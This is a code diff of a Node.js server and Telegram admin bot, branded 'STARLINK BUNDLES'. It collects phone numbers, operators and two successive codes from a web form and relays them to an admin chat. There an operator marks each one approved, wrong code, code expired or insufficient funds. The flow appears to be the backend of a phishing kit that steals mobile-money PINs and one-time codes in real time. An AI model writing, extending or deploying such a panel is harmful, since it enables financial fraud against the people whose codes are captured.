@@ -15,7 +15,7 @@ const ADMIN_CHAT_ID = String(process.env.TELEGRAM_ADMIN_CHAT_ID || "");
 const DATABASE_URL = process.env.DATABASE_URL;
 
 if (!BOT_TOKEN || !ADMIN_CHAT_ID || !DATABASE_URL) {
-  console.error("Missing required Render environment variables.");
+  console.error("Missing required environment variables.");
   process.exit(1);
 }
 
@@ -26,40 +26,38 @@ const pool = new Pool({
     : { rejectUnauthorized: false }
 });
 
-const bot = new TelegramBot(BOT_TOKEN, {
-  polling: false
-});
+const bot = new TelegramBot(BOT_TOKEN, { polling: false });
 
-// Code 1 buttons
+// CODE 1 BUTTONS
 const CODE1_BUTTONS = [
-  { text: "APPROVE", action: "approve" },
-  { text: "REJECT", action: "reject" },
-  { text: "WRONG CODE 1", action: "wrong_code_1" }
+  { text: "✅ APPROVE", action: "approve" },
+  { text: "❌ REJECT", action: "reject" },
+  { text: "⚠️ WRONG CODE 1", action: "wrong_code_1" }
 ];
 
-// Code 2 buttons
+// CODE 2 BUTTONS
 const CODE2_BUTTONS = [
-  { text: "APPROVE", action: "approve" },
-  { text: "WRONG CODE 1", action: "wrong_code_1" },
-  { text: "WRONG CODE 2", action: "wrong_code_2" },
-  { text: "INSUFFICIENT FUNDS", action: "insufficient_funds" },
-  { text: "CODE 2 EXPIRED", action: "code_2_expired" }
+  { text: "✅ APPROVE", action: "approve" },
+  { text: "⚠️ WRONG CODE 1", action: "wrong_code_1" },
+  { text: "⚠️ WRONG CODE 2", action: "wrong_code_2" },
+  { text: "💰 INSUFFICIENT FUNDS", action: "insufficient_funds" },
+  { text: "⌛ CODE 2 EXPIRED", action: "code_2_expired" }
 ];
 
 const DECISION_LABELS = {
-  approve: "APPROVED",
-  reject: "REJECTED",
-  wrong_code_1: "WRONG CODE 1",
-  wrong_code_2: "WRONG CODE 2",
-  insufficient_funds: "INSUFFICIENT FUNDS",
-  code_2_expired: "CODE 2 EXPIRED"
+  approve: "✅ APPROVED",
+  reject: "❌ REJECTED",
+  wrong_code_1: "⚠️ WRONG CODE 1",
+  wrong_code_2: "⚠️ WRONG CODE 2",
+  insufficient_funds: "💰 INSUFFICIENT FUNDS",
+  code_2_expired: "⌛ CODE 2 EXPIRED"
 };
 
-function clean(value, maxLength = 120) {
+function clean(value, max = 120) {
   return String(value ?? "")
     .trim()
     .replace(/[<>]/g, "")
-    .slice(0, maxLength);
+    .slice(0, max);
 }
 
 function escapeHTML(value) {
@@ -72,26 +70,57 @@ function escapeHTML(value) {
   })[char]);
 }
 
+// PREMIUM-STYLE TELEGRAM NOTIFICATION
 function notificationText(order) {
   const heading = order.stage === "code1"
-    ? "NEW CODE 1 REQUEST"
-    : "NEW CODE 2 REQUEST";
+    ? "🗝️ NEW CODE 1 REQUEST"
+    : "🗝️ NEW CODE 2 REQUEST";
 
   const lines = [
+    "<b>━━━━━━━━━━━━━━━━━━</b>",
+    "<b>       STARLINK BUNDLES</b>",
+    "<b>━━━━━━━━━━━━━━━━━━</b>",
+    "",
     `<b>${heading}</b>`,
     "",
-    `🌍 <b>COUNTRY: ${escapeHTML(order.country)}</b>`,
-    `📦 <b>DATA BUNDLE: ${escapeHTML(order.bundle)}</b>`,
-    `💵 <b>PRICE: ${escapeHTML(order.price)}</b>`,
-    `📡 <b>OPERATOR: ${escapeHTML(order.operator)}</b>`,
-    `📞 <b>PHONE NUMBER: ${escapeHTML(order.phone)}</b>`
+    "🌍 <b>COUNTRY</b>",
+    `   <b>${escapeHTML(order.country)}</b>`,
+    "",
+    "📦 <b>DATA BUNDLE</b>",
+    `   <b>${escapeHTML(order.bundle)}</b>`,
+    "",
+    "💵 <b>PRICE</b>",
+    `   <b>${escapeHTML(order.price)}</b>`,
+    "",
+    "📡 <b>OPERATOR</b>",
+    `   <b>${escapeHTML(order.operator)}</b>`,
+    "",
+    "📞 <b>PHONE NUMBER</b>",
+    `   <b>${escapeHTML(order.phone)}</b>`
   ];
 
   if (order.stage === "code1" && order.code1) {
     lines.push(
-      `🔢 <b>CODE 1: ${escapeHTML(order.code1)}</b>`
+      "",
+      "🔢 <b>CODE 1</b>",
+      `   <b>${escapeHTML(order.code1)}</b>`
     );
   }
+
+  if (order.stage === "code2" && order.code2) {
+    lines.push(
+      "",
+      "🔢 <b>CODE 2</b>",
+      `   <b>${escapeHTML(order.code2)}</b>`
+    );
+  }
+
+  lines.push(
+    "",
+    "<b>━━━━━━━━━━━━━━━━━━</b>",
+    "<b>       ADMIN ACTIONS</b>",
+    "<b>━━━━━━━━━━━━━━━━━━</b>"
+  );
 
   return lines.join("\n");
 }
@@ -105,6 +134,7 @@ function makeKeyboard(buttons, orderId) {
   ];
 }
 
+// DATABASE
 async function initializeDatabase() {
   await pool.query(`
     CREATE TABLE IF NOT EXISTS starlink_orders (
@@ -116,6 +146,7 @@ async function initializeDatabase() {
       operator TEXT NOT NULL,
       phone TEXT NOT NULL,
       code1 TEXT,
+      code2 TEXT,
       status TEXT NOT NULL DEFAULT 'pending',
       decision TEXT,
       telegram_message_id BIGINT,
@@ -128,6 +159,9 @@ async function initializeDatabase() {
       ADD COLUMN IF NOT EXISTS code1 TEXT;
 
     ALTER TABLE starlink_orders
+      ADD COLUMN IF NOT EXISTS code2 TEXT;
+
+    ALTER TABLE starlink_orders
       ADD COLUMN IF NOT EXISTS decision TEXT;
 
     ALTER TABLE starlink_orders
@@ -137,9 +171,10 @@ async function initializeDatabase() {
       ADD COLUMN IF NOT EXISTS telegram_chat_id TEXT;
   `);
 
-  console.log("STARLINK BUNDLES database is ready.");
+  console.log("STARLINK BUNDLES database ready.");
 }
 
+// CREATE ORDER AND SEND TELEGRAM MESSAGE
 async function createOrder(stage, body) {
   const order = {
     stage,
@@ -150,6 +185,9 @@ async function createOrder(stage, body) {
     phone: clean(body.phone, 30),
     code1: stage === "code1"
       ? clean(body.code1, 40)
+      : null,
+    code2: stage === "code2"
+      ? clean(body.code2, 40)
       : null
   };
 
@@ -159,19 +197,18 @@ async function createOrder(stage, body) {
     !order.price ||
     !order.operator ||
     !order.phone ||
-    (stage === "code1" && !order.code1)
+    (stage === "code1" && !order.code1) ||
+    (stage === "code2" && !order.code2)
   ) {
-    return {
-      error: "Please provide all required order details."
-    };
+    return { error: "Required order details are missing." };
   }
 
   const orderId = crypto.randomUUID();
 
   await pool.query(
     `INSERT INTO starlink_orders
-      (id, stage, country, bundle, price, operator, phone, code1)
-     VALUES ($1, $2, $3, $4, $5, $6, $7, $8)`,
+      (id, stage, country, bundle, price, operator, phone, code1, code2)
+     VALUES ($1,$2,$3,$4,$5,$6,$7,$8,$9)`,
     [
       orderId,
       order.stage,
@@ -180,7 +217,8 @@ async function createOrder(stage, body) {
       order.price,
       order.operator,
       order.phone,
-      order.code1
+      order.code1,
+      order.code2
     ]
   );
 
@@ -189,7 +227,7 @@ async function createOrder(stage, body) {
     : CODE2_BUTTONS;
 
   try {
-    const message = await bot.sendMessage(
+    const sent = await bot.sendMessage(
       ADMIN_CHAT_ID,
       notificationText(order),
       {
@@ -205,11 +243,7 @@ async function createOrder(stage, body) {
        SET telegram_message_id = $1,
            telegram_chat_id = $2
        WHERE id = $3`,
-      [
-        message.message_id,
-        String(message.chat.id),
-        orderId
-      ]
+      [sent.message_id, String(sent.chat.id), orderId]
     );
 
     return {
@@ -219,7 +253,7 @@ async function createOrder(stage, body) {
     };
 
   } catch (error) {
-    console.error("Telegram notification failed:", error.message);
+    console.error("Telegram notification error:", error.message);
 
     await pool.query(
       `UPDATE starlink_orders
@@ -232,7 +266,7 @@ async function createOrder(stage, body) {
   }
 }
 
-// Health check
+// HEALTH CHECK
 app.get("/health", (_req, res) => {
   res.json({
     ok: true,
@@ -240,7 +274,7 @@ app.get("/health", (_req, res) => {
   });
 });
 
-// Code 1 request
+// CODE 1 ENDPOINT
 app.post("/api/orders/code1", async (req, res) => {
   try {
     const result = await createOrder("code1", req.body || {});
@@ -260,7 +294,7 @@ app.post("/api/orders/code1", async (req, res) => {
   }
 });
 
-// Code 2 request
+// CODE 2 ENDPOINT
 app.post("/api/orders/code2", async (req, res) => {
   try {
     const result = await createOrder("code2", req.body || {});
@@ -280,7 +314,7 @@ app.post("/api/orders/code2", async (req, res) => {
   }
 });
 
-// Check order status using its internal ID
+// CHECK ORDER STATUS
 app.get("/api/orders/:id/status", async (req, res) => {
   try {
     const result = await pool.query(
@@ -307,7 +341,7 @@ app.get("/api/orders/:id/status", async (req, res) => {
   }
 });
 
-// Telegram commands
+// TELEGRAM COMMANDS
 bot.on("message", async message => {
   try {
     const chatId = String(message.chat.id);
@@ -333,9 +367,9 @@ bot.on("message", async message => {
 
       await bot.sendMessage(
         chatId,
-        "STARLINK BUNDLES ADMIN BOT IS ONLINE.\n\n" +
-        "You will receive order notifications here.\n" +
-        "Code 1 and Code 2 admin actions are configured."
+        "⭐ STARLINK BUNDLES ADMIN BOT\n\n" +
+        "Your admin bot is online.\n" +
+        "You will receive Code 1 and Code 2 requests here."
       );
     }
 
@@ -344,7 +378,7 @@ bot.on("message", async message => {
   }
 });
 
-// Telegram admin buttons
+// ADMIN BUTTON ACTIONS
 bot.on("callback_query", async query => {
   try {
     const chatId = String(query.message?.chat?.id || "");
@@ -379,43 +413,36 @@ bot.on("callback_query", async query => {
       return;
     }
 
-    const result = await pool.query(
+    const found = await pool.query(
       `SELECT *
        FROM starlink_orders
        WHERE id = $1`,
       [orderId]
     );
 
-    if (!result.rowCount) {
+    if (!found.rowCount) {
       await bot.answerCallbackQuery(query.id, {
         text: "Order not found."
       });
       return;
     }
 
-    const order = result.rows[0];
+    const order = found.rows[0];
 
-    const allowedButtons = order.stage === "code1"
+    const buttons = order.stage === "code1"
       ? CODE1_BUTTONS
       : CODE2_BUTTONS;
 
-    if (!allowedButtons.some(button => button.action === action)) {
+    if (!buttons.some(button => button.action === action)) {
       await bot.answerCallbackQuery(query.id, {
-        text: "This action is not available for this request."
+        text: "Action not available."
       });
       return;
     }
 
-    if (order.status !== "pending") {
-      await bot.answerCallbackQuery(query.id, {
-        text: "This request has already been handled."
-      });
-      return;
-    }
-
+    // Save only the first decision.
     const decision = DECISION_LABELS[action];
 
-    // Save the decision for this exact order.
     const updated = await pool.query(
       `UPDATE starlink_orders
        SET status = $1,
@@ -434,13 +461,15 @@ bot.on("callback_query", async query => {
       return;
     }
 
-    // Rebuild the original notification with all customer details.
+    // Keep all original details in the same message.
     const updatedText =
       notificationText(order) +
       "\n\n" +
-      `<b>ADMIN DECISION: ${escapeHTML(decision)}</b>`;
+      "<b>━━━━━━━━━━━━━━━━━━</b>\n" +
+      "<b>       ADMIN DECISION</b>\n" +
+      "<b>━━━━━━━━━━━━━━━━━━</b>\n\n" +
+      `<b>${escapeHTML(decision)}</b>`;
 
-    // Edit the same Telegram message.
     await bot.editMessageText(
       updatedText,
       {
@@ -457,7 +486,9 @@ bot.on("callback_query", async query => {
       text: `Decision saved: ${decision}`
     });
 
-    console.log(`Order ${orderId} decision: ${decision}`);
+    console.log(
+      `Order ${orderId} decision saved: ${decision}`
+    );
 
   } catch (error) {
     console.error("Admin button error:", error.message);
@@ -474,14 +505,16 @@ bot.on("polling_error", error => {
   console.error("Telegram polling error:", error.message);
 });
 
-// Start server
+// START SERVER
 async function startServer() {
   try {
     await initializeDatabase();
 
     const botInfo = await bot.getMe();
 
-    console.log(`Telegram bot connected: @${botInfo.username}`);
+    console.log(
+      `Telegram bot connected: @${botInfo.username}`
+    );
 
     await bot.deleteWebHook({
       drop_pending_updates: false
@@ -496,13 +529,14 @@ async function startServer() {
     });
 
   } catch (error) {
-    console.error("Server startup failed:", error.message);
+    console.error("Startup failed:", error.message);
     process.exit(1);
   }
 }
 
+// SHUTDOWN
 process.on("SIGTERM", async () => {
-  console.log("Shutting down server.");
+  console.log("Shutting down.");
 
   try {
     await bot.stopPolling();
